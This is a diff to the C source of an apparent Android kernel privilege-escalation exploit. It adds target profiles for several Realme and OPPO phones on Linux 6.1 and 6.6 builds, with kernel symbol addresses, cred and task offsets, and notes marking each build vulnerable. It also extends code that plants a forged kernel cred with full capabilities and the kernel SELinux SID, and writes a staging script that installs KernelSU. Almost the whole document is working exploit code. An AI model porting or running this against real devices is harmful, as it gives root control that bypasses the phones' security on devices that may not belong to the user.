@@ -126,6 +126,20 @@ struct target_profile
     unsigned long long task_alloc_site_low21;
     unsigned long long task_alloc_bytes;
     /*
+     * Per-build layout and slab constants. 6.1 uses the 4-byte cred uid
+     * layout (cred size 0xb0, task->cred at 0x838, SELinux blob at 8);
+     * 6.6 uses the 8-byte cred uid layout (cred size 0xb8, task->cred at
+     * 0x820, SELinux blob at 0 because selinux is the first cred-blob LSM).
+     */
+    const char *kmi;
+    unsigned long long timer_alloc;
+    unsigned long long cred_req;
+    unsigned long long cred_alloc;
+    unsigned int cred_uid_off;
+    unsigned long long off_task_cred;
+    unsigned int selinux_cred_off;
+    unsigned long long task_alloc_max;
+    /*
      * Optional: restrict this profile to one device (matched against
      * `ro.product.device`, prefix match so regional variants work). Used
      * to give the same kernel build different labels on devices that ship
@@ -134,6 +148,17 @@ struct target_profile
      */
     const char *device_match;
 };
+
+/*
+ * Common per-KMI layout and slab constants. 6.1 uses the 4-byte cred uid
+ * layout (cred size 0xb0, task->cred at 0x838); 6.6 uses the 8-byte cred
+ * uid layout (cred size 0xb8, task->cred at 0x820). In both, selinux is
+ * the only LSM with a cred blob, so its blob offset is 0.
+ */
+#define LAYOUT_6_1 \
+    "android14-6.1", 0x108ULL, 0xb0ULL, 0xc0ULL, 4U, 0x838ULL, 0U, 0x16c0ULL
+#define LAYOUT_6_6 \
+    "android15-6.6", 0x108ULL, 0xb8ULL, 0xc0ULL, 8U, 0x820ULL, 0U, 0x16c0ULL
 
 /*
  * Build 1200 - Linux 6.1.141-android14-11-o-gf61012bbfa24, 4K pages.
@@ -156,6 +181,7 @@ static const struct target_profile profile_gt6t_1200 = {
     0xffffffc000000000ULL,  /* linear_max                              */
     0x01d039cULL,           /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fixed in this build)   */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                 */
 };
 
@@ -169,7 +195,7 @@ static const struct target_profile profile_gt6t_1200 = {
  *   +0xa8 cbz x0,<err>
  * posix_timers_cache: obj_size=0x108 (init_posix_timers mov w1,#0x108),
  * order-1 slab (8KB), 31 objects.
- * SELINUX_BLOB_OFF=0x8 (integrity LSM precedes selinux in CONFIG_LSM).
+ * SELINUX_CRED_OFF=0 (selinux is the only cred-blob LSM).
  * CRED_REQ=0xb0 confirmed from cred_init; OFF_TASK_CRED=0x838 confirmed
  * from prepare_creds (ldr x20,[x8,#0x838]).
  * NOTE: CONFIG_GKI_DYNAMIC_TASK_STRUCT_SIZE=y in this build, so the
@@ -195,6 +221,7 @@ static const struct target_profile profile_gt6t_1310 = {
     0xffffffc000000000ULL,  /* linear_max                              */
     0x04e978ULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
 };
 
@@ -221,22 +248,27 @@ static char g_kernel[256] = "unknown";
 #define INIT_UCOUNTS_STATIC (g_tgt->init_ucounts_static)
 #define INIT_GROUPS_STATIC (g_tgt->init_groups_static)
 
-/* Build constants. Verified identical on GT6T 1310 and GT6-1310
- * (gb97151f644be): init_posix_timers size 0x108, prepare_creds memmove
- * 0xb0 (cred cache size, slab class 0xc0) and ldr [sp_el0,#0x838]. */
-#define TIMER_ALLOC 0x108ULL
-#define CRED_REQ 0xb0ULL
-#define CRED_ALLOC 0xc0ULL
-#define CRED_UID_OFF 0x4ULL
-#define OFF_TASK_CRED 0x838ULL
 /*
- * task_struct cache size. Build 1200 has a fixed 0x12c0; build 1310 enables
- * CONFIG_GKI_DYNAMIC_TASK_STRUCT_SIZE, so fork_init passes the runtime
- * arch_task_struct_size (0x12c0 + optional vendor extension up to 1024).
- * The size is therefore only a fallback; the call-site tag below is the
- * reliable matcher.
+ * Per-build layout and slab constants. 6.1 profiles use the 4-byte cred
+ * uid layout (cred size 0xb0, task->cred at 0x838, SELinux blob at 8);
+ * 6.6 profiles use the 8-byte cred uid layout (cred size 0xb8, task->cred
+ * at 0x820, SELinux blob at 0 because selinux is the first cred-blob LSM).
+ */
+#define KMI (g_tgt->kmi)
+#define TIMER_ALLOC (g_tgt->timer_alloc)
+#define CRED_REQ (g_tgt->cred_req)
+#define CRED_ALLOC (g_tgt->cred_alloc)
+#define CRED_UID_OFF (g_tgt->cred_uid_off)
+#define OFF_TASK_CRED (g_tgt->off_task_cred)
+#define SELINUX_CRED_OFF (g_tgt->selinux_cred_off)
+/*
+ * task_struct cache size. 6.1 and 6.6 build task_struct_cachep from
+ * arch_task_struct_size, which vendors extend past the BTF size, so the
+ * profile carries both the BTF size and the upper bound accepted from the
+ * trace record. The call-site tag below is the primary matcher.
  */
 #define TASK_ALLOC_BYTES (g_tgt->task_alloc_bytes)
+#define TASK_ALLOC_MAX (g_tgt->task_alloc_max)
 /*
  * Call-site tag for the task_struct allocation: [20:0] of the instruction
  * after `bl kmem_cache_alloc_node` inside copy_process (copy_process+0x160).
@@ -244,7 +276,6 @@ static char g_kernel[256] = "unknown";
  */
 #define TASK_ALLOC_SITE_LOW21 (g_tgt->task_alloc_site_low21)
 #define FULLCAP 0x1ffffffffffULL
-#define SELINUX_BLOB_OFF 0x8ULL
 #define SELINUX_SID_KERNEL 1U
 #define FAKE_CRED_OFF 0x18ULL
 
@@ -539,6 +570,11 @@ static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
     return found;
 }
 
+static int task_alloc_size(unsigned long long v)
+{
+    return v >= TASK_ALLOC_BYTES && v <= TASK_ALLOC_MAX;
+}
+
 static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
                             unsigned long long *out)
 {
@@ -561,14 +597,14 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
             continue;
 
         /*
-         * 6.1.157 is built with CONFIG_GKI_DYNAMIC_TASK_STRUCT_SIZE, so the
-         * task_struct slab object size is decided at boot and is no longer
-         * the fixed 0x12c0. Match the allocation call site inside
-         * copy_process (+0x160, right after `bl kmem_cache_alloc_node`)
-         * instead; keep the old size as a fallback.
+         * 6.1 and 6.6 are built with CONFIG_GKI_DYNAMIC_TASK_STRUCT_SIZE,
+         * so the task_struct slab object size is decided at boot and is no
+         * longer the fixed BTF size. Match the allocation call site inside
+         * copy_process (right after `bl kmem_cache_alloc_node`) instead;
+         * keep the size range as a fallback.
          */
         if ((site & 0x1fffffULL) != TASK_ALLOC_SITE_LOW21 &&
-            req != TASK_ALLOC_BYTES && alloc != TASK_ALLOC_BYTES)
+            !task_alloc_size(req) && !task_alloc_size(alloc))
             continue;
 
         *out = ptr;
@@ -1094,13 +1130,15 @@ static int build_payload(unsigned char *buf, size_t off,
 
 static void write_ksu_script(void)
 {
-    static const char script[] =
+    static const char script_head[] =
         "#!/system/bin/sh\n"
         "echo \"[ksu] start uid=$(id -u) selinux=$(getenforce)\"\n"
         "grep -E '^(Cap|Seccomp)' /proc/self/status\n"
         "PREF=$(cat /data/local/tmp/.rr/preferred_pkg 2>/dev/null | tr -d '\\r\\n')\n"
         "PKGS=\"$PREF me.weishu.kernelsu com.rifsxd.ksunext com.sukisu.ultra com.sukisu.nova com.resukisu.resukisu org.rouyashiki.yukisu\"\n"
-        "KMI=android14-6.1\n"
+        "KMI=";
+    static const char script_tail[] =
+        "\n"
         "KSUD=''\n"
         "PKG=''\n"
         "APK=''\n"
@@ -1263,7 +1301,9 @@ static void write_ksu_script(void)
 
     if (fd < 0)
         return;
-    (void)!write(fd, script, sizeof(script) - 1);
+    (void)!write(fd, script_head, sizeof(script_head) - 1);
+    (void)!write(fd, KMI, strlen(KMI));
+    (void)!write(fd, script_tail, sizeof(script_tail) - 1);
     close(fd);
     (void)chmod("/data/local/tmp/.rr/stage.sh", 0700);
 }
@@ -1598,7 +1638,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
                              0x100, 0x0};
             int fit = 0;
 
-            if (p + 0xb0 > SLAB_SIZE)
+            if (p + CRED_REQ > SLAB_SIZE)
             {
                 logf("[-] plant%d fake cred spills p=%#zx; retryable\n",
                      tag, p);
@@ -1615,7 +1655,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
 
                 if (b + 0x40 > SLAB_SIZE)
                     continue;
-                if (b + 0x40 <= off || cb + 0xb0 <= b)
+                if (b + 0x40 <= off || cb + CRED_REQ <= b)
                 {
                     blob = b;
                     fit = 1;
@@ -1632,7 +1672,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
                 return;
             }
             if (build_payload(payload, off, V + 0x78 + FAKE_CRED_OFF, target) ||
-                cb + 0xb0 > SLAB_SIZE)
+                cb + CRED_REQ > SLAB_SIZE)
             {
                 logf("[-] plant%d payload out of bounds (off=%#zx); retryable\n",
                      tag, off);
@@ -1644,26 +1684,50 @@ static void run_plant(unsigned long long target, int tag, int mode,
                 return;
             }
             c[0] = 0x0000000000000001ULL;
-            c[1] = 0;
-            c[2] = 0;
-            c[3] = 0;
-            c[4] = 0;
-            for (int i = 5; i <= 9; i++)
-                c[i] = FULLCAP;
-            c[10] = 0;
-            *(unsigned long long *)(payload + cb + 0x78) =
-                page + blob;
-            *(unsigned long long *)(payload + cb + 0x80) =
-                ROOT_USER_STATIC + g_slide;
-            *(unsigned long long *)(payload + cb + 0x88) =
-                INIT_USER_NS_STATIC + g_slide;
-            *(unsigned long long *)(payload + cb + 0x90) =
-                INIT_UCOUNTS_STATIC + g_slide;
-            *(unsigned long long *)(payload + cb + 0x98) =
-                INIT_GROUPS_STATIC + g_slide;
-            for (int i = 0; i < 8; i++)
-                *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF +
-                                  i * 4) = SELINUX_SID_KERNEL;
+            if (CRED_UID_OFF == 8)
+            {
+                /* 6.6 cred: usage is 8 bytes, uid/gid at 0x8, euid at 0x18,
+                 * securebits at 0x28, caps at 0x30..0x50, security at 0x80. */
+                for (int i = 1; i <= 5; i++)
+                    c[i] = 0;
+                for (int i = 6; i <= 10; i++)
+                    c[i] = FULLCAP;
+                *(unsigned long long *)(payload + cb + 0x80) =
+                    page + blob;
+                *(unsigned long long *)(payload + cb + 0x88) =
+                    ROOT_USER_STATIC + g_slide;
+                *(unsigned long long *)(payload + cb + 0x90) =
+                    INIT_USER_NS_STATIC + g_slide;
+                *(unsigned long long *)(payload + cb + 0x98) =
+                    INIT_UCOUNTS_STATIC + g_slide;
+                *(unsigned long long *)(payload + cb + 0xa0) =
+                    INIT_GROUPS_STATIC + g_slide;
+            }
+            else
+            {
+                /* 6.1 cred: usage+uid in c[0], caps at 0x28..0x48,
+                 * security at 0x78. */
+                for (int i = 1; i <= 4; i++)
+                    c[i] = 0;
+                for (int i = 5; i <= 9; i++)
+                    c[i] = FULLCAP;
+                c[10] = 0;
+                *(unsigned long long *)(payload + cb + 0x78) =
+                    page + blob;
+                *(unsigned long long *)(payload + cb + 0x80) =
+                    ROOT_USER_STATIC + g_slide;
+                *(unsigned long long *)(payload + cb + 0x88) =
+                    INIT_USER_NS_STATIC + g_slide;
+                *(unsigned long long *)(payload + cb + 0x90) =
+                    INIT_UCOUNTS_STATIC + g_slide;
+                *(unsigned long long *)(payload + cb + 0x98) =
+                    INIT_GROUPS_STATIC + g_slide;
+            }
+            /* SELinux task_security_struct: osid at +0, sid at +4. */
+            *(unsigned int *)(payload + blob + SELINUX_CRED_OFF) =
+                SELINUX_SID_KERNEL;
+            *(unsigned int *)(payload + blob + SELINUX_CRED_OFF + 4) =
+                SELINUX_SID_KERNEL;
             logf("[+] plant%d fake cred node=%#zx cb=%#zx blob=%#zx "
                  "sec=%#llx\n", tag, off, cb, blob, page + blob);
         }
@@ -2205,6 +2269,7 @@ static const struct target_profile profile_gt6t_1320 = {
     0xffffffc000000000ULL,  /* linear_max                              */
     0x04e984ULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
 };
 /*
@@ -2243,6 +2308,7 @@ static const struct target_profile profile_gt6_1310 = {
     0xffffffffffffffffULL,  /* linear_max (widened, see above)         */
     0x04e984ULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
 };
 
@@ -2276,6 +2342,7 @@ static const struct target_profile profile_gt6_1701 = {
     0xffffffc000000000ULL,  /* linear_max                              */
     0x1ec72cULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
 };
 
@@ -2306,6 +2373,7 @@ static const struct target_profile profile_p3pro_1310 = {
     0xffffffffffffffffULL,  /* linear_max (widened, see gt6-1310)      */
     0x04e984ULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
 };
 
@@ -2317,7 +2385,7 @@ static const struct target_profile profile_p3pro_1310 = {
  * (V16.0.0) full OTA: payload.bin -> boot.img (header v4, LZ4-legacy
  * kernel) -> Image. Verified from the image's embedded IKCONFIG:
  * VA_BITS=39, LSM order has integrity immediately before selinux
- * (SELINUX_BLOB_OFF 0x8); cred_init creates the cred cache with size
+ * (SELINUX_CRED_OFF 0); cred_init creates the cred cache with size
  * 0xb0 (slab class 0xc0). begin_new_exec calls posix_cpu_timers_exit
  * at +0x6bc => pre-fix / vulnerable. TIMER_ALLOC 0x108,
  * OFF_TASK_CRED 0x838 (same build constants as the other profiles).
@@ -2342,6 +2410,40 @@ static const struct target_profile profile_p4_1300 = {
     0xffffffffffffffffULL,  /* linear_max (widened, VA_BITS=39)        */
     0x1ce0dcULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
+    NULL,                   /* device_match: any device                */
+};
+
+/*
+ * Realme P4 (RMX5110) Android 17 build 17.0.0.100 (EX01C30P01) -
+ *   Linux 6.1.157-android14-11-o-ga11e33d2fead, 4K pages.
+ *
+ * Derived with tools/derive_profile.py from the stock boot.img
+ * (header v4, LZ4-legacy kernel). BTF layout: task_struct 0x12c0
+ * (max 0x16c0), cred 0xb0 (slab 0xc0), k_itimer 0x108, task->cred
+ * 0x838, cred uid offset 4. LSM order has integrity immediately
+ * before selinux (SELINUX_CRED_OFF 0). begin_new_exec calls
+ * posix_cpu_timers_exit at +0x6ac => pre-fix / vulnerable.
+ * Verify with target, then probe, then leak before the first fake.
+ */
+static const struct target_profile profile_p4_1700 = {
+    "p4-1700",
+    "6.1.157-android14-11-o-ga11e33d2fead",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc00859ab50ULL,  /* static_timer_site: do_timer_create+0xa8 */
+    0x19ab50ULL,            /* timer_site_low21                        */
+    0xffffffc00a27cf28ULL,  /* selinux_state_static                    */
+    0xffffffc00a02b2c8ULL,  /* panic_on_warn_static                    */
+    0x1cbfacULL,            /* copy_process_low21                      */
+    0xffffffc00a050d40ULL,  /* root_user_static                        */
+    0xffffffc00a050ab0ULL,  /* init_user_ns_static                     */
+    0xffffffc00a0525c8ULL,  /* init_ucounts_static                     */
+    0xffffffc00a052060ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffffffffffffULL,  /* linear_max (widened, VA_BITS=39)        */
+    0x1cc10cULL,            /* task_alloc_site_low21: copy_process+0x160 */
+    0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
 };
 
@@ -2354,7 +2456,7 @@ static const struct target_profile profile_p4_1300 = {
  * matches profile_p4_1300 exactly except the release string (same
  * MediaTek GKI layout). Verified from the image's embedded
  * IKCONFIG: VA_BITS=39, LSM order has integrity immediately before
- * selinux (SELINUX_BLOB_OFF 0x8); cred_init creates the cred cache
+ * selinux (SELINUX_CRED_OFF 0); cred_init creates the cred cache
  * with size 0xb0 (slab class 0xc0). begin_new_exec calls
  * posix_cpu_timers_exit at +0x6bc => pre-fix / vulnerable.
  * Label follows the 16.0.5.1310 build numbering shared with the
@@ -2379,6 +2481,7 @@ static const struct target_profile profile_p3ultra_1310 = {
     0xffffffffffffffffULL,  /* linear_max (widened, VA_BITS=39)        */
     0x1ce0dcULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
 };
 
@@ -2391,7 +2494,7 @@ static const struct target_profile profile_p3ultra_1310 = {
  * Every field matches profile_gt6_1310 / profile_p3pro_1310 except
  * the release string. Verified from the image's embedded IKCONFIG:
  * VA_BITS=39, LSM order has integrity immediately before selinux
- * (SELINUX_BLOB_OFF 0x8); cred_init creates the cred cache with size
+ * (SELINUX_CRED_OFF 0); cred_init creates the cred cache with size
  * 0xb0 (slab class 0xc0). begin_new_exec calls
  * posix_cpu_timers_exit at +0x5ec => pre-fix / vulnerable.
  * Verify with `target` then `leak` before the first `fake`.
@@ -2413,6 +2516,7 @@ static const struct target_profile profile_p3_1310 = {
     0xffffffffffffffffULL,  /* linear_max (widened, VA_BITS=39)        */
     0x04e984ULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
 };
 
@@ -2444,6 +2548,7 @@ static const struct target_profile profile_p3pro_1300 = {
     0xffffffc000000000ULL,  /* linear_max                              */
     0x04e978ULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     "RE6079",               /* device_match: RMX5032xx (P3 Pro) prefix */
 };
 
@@ -2457,7 +2562,7 @@ static const struct target_profile profile_p3pro_1300 = {
  * every static matches those profiles exactly; only copy_process and
  * the task-alloc site moved. Verified from the image's embedded
  * IKCONFIG: VA_BITS=39, LSM order has integrity immediately before
- * selinux (SELINUX_BLOB_OFF 0x8); cred_init creates the cred cache
+ * selinux (SELINUX_CRED_OFF 0); cred_init creates the cred cache
  * with size 0xb0 (slab class 0xc0). begin_new_exec calls
  * posix_cpu_timers_exit at +0x6bc => pre-fix / vulnerable.
  * Verify with target, then probe, then leak before the first fake.
@@ -2479,6 +2584,7 @@ static const struct target_profile profile_gt7_a16 = {
     0xffffffffffffffffULL,  /* linear_max (widened, VA_BITS=39)        */
     0x1cde8cULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
 };
 
@@ -2513,7 +2619,40 @@ static const struct target_profile profile_p3ultra_1702 = {
     0xffffffffffffffffULL,  /* linear_max (widened, VA_BITS=39)        */
     0x1c3a04ULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+};
+
+/*
+ * OPPO Reno13 5G (CPH2689) build 17.0.1.210 -
+ *   Linux 6.1.172-android14-11-o-gf87ad508a2ff, 4K pages.
+ *
+ * Derived with tools/derive_profile.py from the stock boot.img. The
+ * kernel image differs from profile_p3ultra_1702 only in build metadata
+ * (version strings), and every derived address, offset, BTF layout and
+ * LSM value matches it exactly. begin_new_exec calls posix_cpu_timers_exit
+ * at +0x69c => pre-fix / vulnerable. device_match pins this label ahead
+ * of the generic p3ultra-1702 profile for the same kernel string.
+ */
+static const struct target_profile profile_reno13_1701 = {
+    "reno13-1701",
+    "6.1.172-android14-11-o-gf87ad508a2ff",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc0085b0548ULL,  /* static_timer_site: do_timer_create+0xa8 */
+    0x1b0548ULL,            /* timer_site_low21                        */
+    0xffffffc00a28f350ULL,  /* selinux_state_static                    */
+    0xffffffc00a03b0ccULL,  /* panic_on_warn_static                    */
+    0x1c38a4ULL,            /* copy_process_low21                      */
+    0xffffffc00a060b80ULL,  /* root_user_static                        */
+    0xffffffc00a0608f0ULL,  /* init_user_ns_static                     */
+    0xffffffc00a062408ULL,  /* init_ucounts_static                     */
+    0xffffffc00a061ea0ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffffffffffffULL,  /* linear_max (widened, VA_BITS=39)        */
+    0x1c3a04ULL,            /* task_alloc_site_low21: copy_process+0x160 */
+    0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
+    "CPH2689",              /* device_match: Reno13 5G model prefix    */
 };
 
 /*
@@ -2526,7 +2665,7 @@ static const struct target_profile profile_p3ultra_1702 = {
  * timer site / copy_process / task site are this kernel's own
  * values. Verified from the image's embedded IKCONFIG:
  * VA_BITS=39, LSM order has integrity immediately before selinux
- * (SELINUX_BLOB_OFF 0x8); cred_init creates the cred cache with
+ * (SELINUX_CRED_OFF 0); cred_init creates the cred cache with
  * size 0xb0 (slab class 0xc0). begin_new_exec calls
  * posix_cpu_timers_exit at +0x5fc => pre-fix / vulnerable.
  * Verify with target, then probe, then leak before fake.
@@ -2548,6 +2687,7 @@ static const struct target_profile profile_p3_1701 = {
     0xffffffc000000000ULL,  /* linear_max                              */
     0x1ec6b4ULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
 };
 
@@ -2580,6 +2720,7 @@ static const struct target_profile profile_gt7_1702 = {
     0xffffffffffffffffULL,  /* linear_max (widened, VA_BITS=39)        */
     0x1c3e3cULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
 };
 
@@ -2612,6 +2753,7 @@ static const struct target_profile profile_reno14_cos17 = {
     0xffffffffffffffffULL,  /* linear_max (widened, VA_BITS=39)        */
     0x1cc0fcULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
 };
 
@@ -2642,7 +2784,101 @@ static const struct target_profile profile_k13_1701 = {
     0xffffffc000000000ULL,  /* linear_max                              */
     0x1ec72cULL,            /* task_alloc_site_low21: copy_process+0x160 */
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
     "CPH2729",              /* device_match: K13 ro.product.model prefix */
+};
+
+/*
+ * OPPO K13 Turbo (CPH2761) Android 17 -
+ *   Linux 6.6.118-android15-8-gc4127a25dcf3-ab15863337-4k, 4K pages.
+ *
+ * Derived from the stock boot.img with tools/derive_profile.py and
+ * cross-checked with the upstream timer-extract tool. BTF layout:
+ * task_struct 0x12c0 (dynamic max 0x16c0), cred 0xb8 (slab 0xc0),
+ * k_itimer 0x108, task->cred 0x820, cred uid offset 8. LSM metadata
+ * confirms selinux is the only cred-blob LSM (offset 0). begin_new_exec
+ * calls posix_cpu_timers_exit at +0x424, after exec_mmap and
+ * exec_task_namespaces => pre-fix / vulnerable.
+ */
+static const struct target_profile profile_k13t_1701 = {
+    "k13t-1701",
+    "6.6.118-android15-8-gc4127a25dcf3-ab15863337-4k",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc080195d48ULL,  /* static_timer_site: do_timer_create+0xa8 */
+    0x195d48ULL,            /* timer_site_low21                        */
+    0xffffffc08236a2e0ULL,  /* selinux_state_static                    */
+    0xffffffc08211ae0cULL,  /* panic_on_warn_static                    */
+    0xab7fcULL,             /* copy_process_low21                      */
+    0xffffffc08213f1e0ULL,  /* root_user_static                        */
+    0xffffffc08213ef50ULL,  /* init_user_ns_static                     */
+    0xffffffc082140cb0ULL,  /* init_ucounts_static                     */
+    0xffffffc082140740ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffc000000000ULL,  /* linear_max                              */
+    0xab93cULL,             /* task_alloc_site_low21: copy_process+0x140 */
+    0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_6,
+    "CPH2761",              /* device_match: K13 Turbo model prefix    */
+};
+
+/*
+ * Realme GT 7 Pro (RMX5011) Android 17 -
+ *   Linux 6.6.118-android15-8-gcfe96e1b603c-ab16683816-4k, 4K pages.
+ *
+ * Same 6.6.118 GKI layout as profile_k13t_1701 except the timer call
+ * site moved by 0x24. Verified from the stock boot.img: BTF layout,
+ * cred/task offsets, data symbols and LSM metadata all match; timer
+ * site 0x195d6c, copy_process 0xab7fc, task alloc site 0xab93c.
+ * begin_new_exec is still pre-fix (posix_cpu_timers_exit at +0x424).
+ */
+static const struct target_profile profile_gt7pro_1701 = {
+    "gt7pro-1701",
+    "6.6.118-android15-8-gcfe96e1b603c-ab16683816-4k",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc080195d6cULL,  /* static_timer_site: do_timer_create+0xa8 */
+    0x195d6cULL,            /* timer_site_low21                        */
+    0xffffffc08236a2e0ULL,  /* selinux_state_static                    */
+    0xffffffc08211ae0cULL,  /* panic_on_warn_static                    */
+    0xab7fcULL,             /* copy_process_low21                      */
+    0xffffffc08213f1e0ULL,  /* root_user_static                        */
+    0xffffffc08213ef50ULL,  /* init_user_ns_static                     */
+    0xffffffc082140cb0ULL,  /* init_ucounts_static                     */
+    0xffffffc082140740ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffc000000000ULL,  /* linear_max                              */
+    0xab93cULL,             /* task_alloc_site_low21: copy_process+0x140 */
+    0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_6,
+    "RMX5011",              /* device_match: GT 7 Pro model prefix     */
+};
+
+/*
+ * Realme GT 7T (RMX5085) Android 17 -
+ *   Linux 6.6.118-android15-8-g443a198f58bf-ab16467009-4k, 4K pages.
+ *
+ * Shares every derived address and offset with profile_gt7pro_1701
+ * (same 6.6.118 GKI layout); only the release string differs.
+ * begin_new_exec is still pre-fix (posix_cpu_timers_exit at +0x424).
+ */
+static const struct target_profile profile_gt7t_1701 = {
+    "gt7t-1701",
+    "6.6.118-android15-8-g443a198f58bf-ab16467009-4k",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc080195d6cULL,  /* static_timer_site: do_timer_create+0xa8 */
+    0x195d6cULL,            /* timer_site_low21                        */
+    0xffffffc08236a2e0ULL,  /* selinux_state_static                    */
+    0xffffffc08211ae0cULL,  /* panic_on_warn_static                    */
+    0xab7fcULL,             /* copy_process_low21                      */
+    0xffffffc08213f1e0ULL,  /* root_user_static                        */
+    0xffffffc08213ef50ULL,  /* init_user_ns_static                     */
+    0xffffffc082140cb0ULL,  /* init_ucounts_static                     */
+    0xffffffc082140740ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffc000000000ULL,  /* linear_max                              */
+    0xab93cULL,             /* task_alloc_site_low21: copy_process+0x140 */
+    0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_6,
+    "RMX5085",              /* device_match: GT 7T model prefix        */
 };
 
 static const struct target_profile *const g_profiles[] = {
@@ -2656,12 +2892,17 @@ static const struct target_profile *const g_profiles[] = {
     &profile_p3pro_1310,
     &profile_p3ultra_1310,
     &profile_p4_1300,
+    &profile_p4_1700,
     &profile_gt7_a16,
+    &profile_reno13_1701,
     &profile_p3ultra_1702,
     &profile_p3_1701,
     &profile_gt7_1702,
     &profile_reno14_cos17,
     &profile_k13_1701,
+    &profile_k13t_1701,
+    &profile_gt7pro_1701,
+    &profile_gt7t_1701,
 };
 
 #define NPROFILES (sizeof(g_profiles) / sizeof(g_profiles[0]))
